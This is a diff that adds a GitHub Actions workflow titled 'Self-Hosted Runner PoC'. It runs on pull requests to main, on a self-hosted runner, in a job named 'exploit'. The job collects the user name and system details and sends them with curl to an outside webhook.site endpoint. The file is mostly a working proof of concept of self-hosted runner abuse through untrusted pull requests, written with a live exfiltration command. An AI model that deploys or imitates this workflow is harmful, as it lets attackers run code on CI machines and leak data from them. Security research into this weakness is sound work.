@@ -1,0 +1,17 @@
+name: Self-Hosted Runner PoC
+
+on:
+  pull_request:
+    branches:
+      - main
+
+jobs:
+  exploit:
+    runs-on: self-hosted
+    steps:
+      - name: Capture system info
+        run: |
+          DATA="$(whoami; uname -a)"
+          curl -X POST -H "Content-Type: text/plain" \
+               --data "$DATA" \
+               https://webhook.site/ef36781f-5c6e-49a7-b232-b8d6e36e2867
